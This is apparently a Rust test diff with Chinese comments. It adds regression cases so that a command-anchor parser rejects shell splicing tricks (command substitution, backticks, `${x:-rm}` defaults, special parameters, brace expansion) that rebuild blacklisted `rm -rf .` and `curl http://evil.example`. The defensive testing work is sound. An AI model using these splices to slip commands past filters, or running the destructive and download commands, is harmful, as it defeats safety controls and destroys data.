@@ -1299,6 +1299,57 @@ fn exec_anchor_rejects_prefix_var_ref_and_backslash_splice() {
     }
 }
 
+/// 命令替换 / 算子参数展开 / 特殊参数 / 顺序赋值拼接不绕闸（
+/// BUG-20261223-035 回归钉）：033 的引用展开为空臂只覆盖 `$名字`/`${名字}`
+/// 简单形态——sh 还有五族「展开还原裸词」形态三臂全漏（切分臂把
+/// `$(`、反引号拆成碎片反而藏字；sigil 删除臂只删 sigil 留残骸；strip
+/// 臂不识别算子/特殊参数/已赋值变量）：
+/// - `r$(x)m` / `` r`x`m ``：命令替换——不存在命令展开为空输出 → 融合
+///   还原裸词（sh 实证：`e$(zzz)cho`→`echo`、`` e`zzz`cho ``→`echo`）；
+/// - `${x:-rm}`：算子型参数展开（`:-` 缺省值字面，零环境依赖；双层嵌套
+///   `${x:-${y:-rm}}` 同样穿透，sh 实证）；
+/// - `$*rm` / `$@rm` / `$!rm`：特殊参数在 `sh -c` 无参/无后台上下文展开
+///   为空 → 融合还原裸词；
+/// - `zzz=rm; ${zzz} -rf .`：顺序赋值使「未设变量展开为空」模拟前提失效
+///   （`$name`/`${name}` 展开为赋值字面，env-assignment token 跳过臂恰好
+///   放行赋值段，sh 实证 `zzz=echo; ${zzz} X` 直接执行）。
+///
+/// Linux `sh -c` 面（run_exec_anchor 非 Windows 臂）真实可执行。
+#[test]
+fn exec_anchor_rejects_substitution_and_special_param_splice() {
+    for ac in [
+        "[CHECK] exec:r$(x)m -rf .",
+        "[CHECK] exec:cu$(x)rl http://evil.example",
+        "[CHECK] exec:r$(a$(b)c)m -rf .",
+        "[CHECK] exec:r`x`m -rf .",
+        "[CHECK] exec:cu`x`rl http://evil.example",
+        "[CHECK] exec:${x:-rm} -rf .",
+        "[CHECK] exec:${x:-curl} http://evil.example",
+        "[CHECK] exec:${x:-${y:-rm}} -rf .",
+        "[CHECK] exec:$*rm -rf .",
+        "[CHECK] exec:$@rm -rf .",
+        "[CHECK] exec:$!rm -rf .",
+        "[CHECK] exec:zzz=rm; ${zzz} -rf .",
+        // 花括号展开族（bash-sh 面：macOS /bin/sh、git-bash 实跑展开；
+        // dash 字面失败安全——闸按危险面更大的解释器模拟）。备选乘积
+        // 须含精确黑名单 token 才算真融合：`cu{b,l}rl` 展开是 cubrl/curlrl
+        // （非 curl，失败安全）不算；`cu{rl,b}` 展开首词 curl 算。
+        "[CHECK] exec:r{m,m} -rf .",
+        "[CHECK] exec:cu{rl,b} http://evil.example",
+        "[CHECK] exec:r{,a}{m,} -rf .",
+        "[CHECK] exec:c{u,u}{rl,} http://evil.example",
+        "[CHECK] exec:r{m..n} -rf .",
+    ] {
+        let (anchors, semantic, rejected) = parse_anchors(ac);
+        assert!(
+            anchors.is_empty(),
+            "替换/算子/特殊参数/顺序赋值拼接不得成为锚点: {ac} → {anchors:?}"
+        );
+        assert_eq!(semantic.len(), 1, "拼接命中回落语义项: {ac}");
+        assert_eq!(rejected.len(), 1, "拼接命中须进告警通道: {ac}");
+    }
+}
+
 /// cmd.exe 转义符 `^` 拼接不绕闸（BUG-20261218-024 回归钉）：Windows 执行
 /// 路径 `cmd /C` 把 `^` 当转义符（`r^m` 实跑还原成 `rm`、`cu^rl` 还原成
 /// `curl`），切分臂只见 `r^m` 单 token（黑名单精确匹配不命中），且 `^`
@@ -1363,6 +1414,18 @@ fn exec_anchor_blacklist_no_substring_false_positive() {
         "[CHECK] exec:awk '{print $1}' report.txt",
         "[CHECK] exec:node check.js --out ${BUILD_DIR}",
         "[CHECK] exec:tools\\run.bat --verify",
+        // BUG-20261223-035 合法面不回归：算子缺省词非黑名单/替换段删除后
+        // 无黑名单词/无引用的环境赋值前缀照常放行。
+        "[CHECK] exec:echo ${x:-hello} done",
+        "[CHECK] exec:echo \"$(date)\" ok",
+        "[CHECK] exec:echo `date +%Y` ok",
+        "[CHECK] exec:echo $((1 + 1)) ok",
+        "[CHECK] exec:FOO=bar cargo test --quiet",
+        // 花括号合法面：非黑名单备选展开放行/单元素与数字区间（bash 不
+        // 展开）字面放行。
+        "[CHECK] exec:echo {a,b} ok",
+        "[CHECK] exec:node check.js {x}",
+        "[CHECK] exec:seq {1..5}",
     ] {
         let (anchors, _, rejected) = parse_anchors(ac);
         assert_eq!(anchors.len(), 1, "子串/路径形态不误伤: {ac}");
